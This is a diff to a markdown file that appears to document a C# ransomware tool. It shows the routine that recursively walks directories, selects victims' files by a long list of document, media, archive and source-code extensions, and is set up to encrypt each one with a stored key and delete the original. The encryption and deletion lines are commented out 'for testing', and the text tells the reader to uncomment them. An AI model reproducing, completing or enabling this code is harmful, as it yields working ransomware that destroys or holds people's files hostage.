@@ -4,6 +4,9 @@ This method is responsible for getting all files in a Directory and Sub-Director
 
 Encryption is disabled for testing purposes but you can uncomment the line `//Crypto.FileEncrypt(s, Properties.Settings.Default.key);` to also encrypt files the application has found.
 ```csharp
+string[] file;
+        private void ShowAllFoldersUnder(string path, int indent)
+        {
             try
             {
                 if ((File.GetAttributes(path) & FileAttributes.ReparsePoint)
@@ -11,39 +14,56 @@ Encryption is disabled for testing purposes but you can uncomment the line `//Cr
                 {
                     foreach (string folder in Directory.GetDirectories(path))
                     {
-                        try
+                        if (!folder.Contains("System Volume Information"))
                         {
-                            file = Directory.GetFiles(Path.GetFullPath(folder));
-                        } catch { }
-
-                        foreach(string s in file)
-                        {
-                            string ext = Path.GetExtension(s);
-                            var validExtensions = new[]
+                            try
                             {
+                                file = Directory.GetFiles(Path.GetFullPath(folder));
+                            }
+                            catch (Exception ex) { write(ex.Message); }
+
+                            foreach (string s in file)
+                            {
+                                string ext = Path.GetExtension(s);
+                                var validExtensions = new[]
+                                {
                                 ".jpg", ".jpeg", ".gif", ".mp3", ".m4a", ".wav", ".pdf", ".raw", ".bat", ".json", ".doc", ".txt", ".png", ".cs", ".c", ".java", ".h", ".rar", ".zip", ".7zip",
                                 ".doc", ".docx", ".xls", ".xlsx", ".ppt", ".pptx", ".odt", ".csv", ".sql", ".mdb", ".sln", ".php", ".asp", ".aspx", ".html", ".xml", ".psd", ".xhtml", ".odt", ".ods", ".wma",
                                 ".wav", ".mpa", ".ogg", ".arj", ".deb", ".pkg", ".rar", ".tar.gz", ".gz", ".zip", ".py", ".pl", ".bin", ".ai" ,".ico",
                                 ".asp", ".aspx", ".css", ".js", ".py", ".sh", ".vb", "java", ".cpp"
                             };
 
-                            var skipPath = new[]
-                            {
+                                // "skipPath" is experimental and currently not working
+                                var skipPath = new[]
+                                {
                                 "System32", "WinSxS", "Program Files"
                             };
 
-                            if (validExtensions.Contains(ext) && !skipPath.Contains(s))
-                            {
-                                // Uncomment Line below to encrypt files
-                                //Crypto.FileEncrypt(s, Properties.Settings.Default.key);
-                                write("Encrypted " + s);
-                            }
+                                if (validExtensions.Contains(ext.ToLower()))
+                                {
+                                    //Task.Run(() => Crypto.FileEncrypt(s, Properties.Settings.Default.key));
 
+                                    try
+                                    {
+                                        //File.Delete(s);
+                                    }
+                                    catch (Exception ex2)
+                                    {
+                                        write("Cant delete file " + ex2.Message);
+                                        Log(ex2.Message, "ShowAllFoldersUnder > Delete Error");
+                                    }
+
+                                    write("Encrypted " + s);
+                                }
+
+                            }
                         }
 
                         ShowAllFoldersUnder(folder, indent + 2);
                     }
                 }
             }
-            catch (UnauthorizedAccessException e) { write(e.Message); }
+            catch (Exception e) { write(e.Message); Log(e.Message, "ShowAllFolderUnder > General Error"); }
+            
+        }
 ```
